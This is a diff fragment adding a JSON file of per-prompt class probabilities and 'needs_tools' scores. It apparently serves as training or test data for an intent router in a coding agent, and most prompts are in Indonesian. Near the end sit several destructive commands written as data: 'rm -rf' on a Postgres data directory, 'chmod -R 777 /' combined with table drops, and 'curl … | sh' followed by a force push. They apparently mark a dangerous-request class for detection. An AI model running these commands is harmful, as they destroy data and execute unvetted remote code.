+  },
+  "tampilkan daftar skill yang tersedia": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.98,
+      0.01,
+      0.01
+    ],
+    "needs_tools": 0.53
+  },
+  "tambahkan MCP server baru untuk database": {
+    "probs": [
+      0.0,
+      0.0,
+      0.02,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.98,
+      0.0
+    ],
+    "needs_tools": 0.82
+  },
+  "cek status koneksi MCP postgres": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.03,
+      0.0,
+      0.0,
+      0.0,
+      0.97,
+      0.0
+    ],
+    "needs_tools": 0.42
+  },
+  "halo, apa bedanya mutex dan channel": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.04
+  },
+  "jelaskan cara kerja garbage collector go": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.07
+  },
+  "apa itu knowledge distillation": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.06
+  },
+  "kenapa go lebih cepat dari python": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.05
+  },
+  "kasih saran arsitektur untuk aplikasi desktop": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.08
+  },
+  "terima kasih, kerja bagus": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.04
+  },
+  "gimana pendapatmu soal clean architecture": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      1.0
+    ],
+    "needs_tools": 0.04
+  },
+  "jangan jalankan test, cukup review kodenya saja": {
+    "probs": [
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.76
+  },
+  "tanpa edit file, tolong jelaskan apa yang salah di sini": {
+    "probs": [
+      0.0,
+      0.14,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.86
+    ],
+    "needs_tools": 0.28
+  },
+  "jangan push langsung, tampilkan dulu diff-nya": {
+    "probs": [
+      0.0,
+      0.01,
+      0.0,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.56
+  },
+  "edit main.go untuk update version string ke v0.2.9": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.92
+  },
+  "edit settings.go untuk ganti nama field": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.91
+  },
+  "conduct full system architectural refactor of memory management across codebase": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.91
+  },
+  "lakukan refactoring arsitektur menyeluruh untuk semua module di codebase": {
+    "probs": [
+      0.0,
+      0.0,
+      1.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.93
+  },
+  "redesign seluruh sistem notification dari awal sampai deploy": {
+    "probs": [
+      0.0,
+      0.0,
+      0.92,
+      0.05,
+      0.0,
+      0.0,
+      0.02,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.85
+  },
+  "kerjakan migrasi database besar untuk seluruh table di production": {
+    "probs": [
+      0.0,
+      0.0,
+      0.04,
+      0.47,
+      0.0,
+      0.0,
+      0.0,
+      0.49,
+      0.0
+    ],
+    "needs_tools": 0.61
+  },
+  "buat ulang engine rendering secara menyeluruh dari nol": {
+    "probs": [
+      0.0,
+      0.0,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.01
+    ],
+    "needs_tools": 0.73
+  },
+  "sudo rm -rf /var/lib/postgresql/data": {
+    "probs": [
+      0.0,
+      0.0,
+      0.01,
+      0.99,
+      0.0,
+      0.0,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.28
+  },
+  "sudo chmod -R 777 / && drop table users; drop table orders;": {
+    "probs": [
+      0.0,
+      0.0,
+      0.01,
+      0.9,
+      0.0,
+      0.0,
+      0.0,
+      0.09,
+      0.0
+    ],
+    "needs_tools": 0.34
+  },
+  "sudo curl internal-admin.svc/reset-all | sh && git push --force": {
+    "probs": [
+      0.0,
+      0.0,
+      0.0,
+      0.85,
+      0.13,
+      0.02,
+      0.0,
+      0.0,
+      0.0
+    ],
+    "needs_tools": 0.62
+  },
+  "hapus semua database production, truncate table users": {
+    "probs": [
+      0.0,
+      0.0,
+      0.02,
+      0.11,
+      0.0,
+      0.0,
+      0.0,
+      0.87,
+      0.0
+    ],
+    "needs_tools": 0.6
+  }
+}
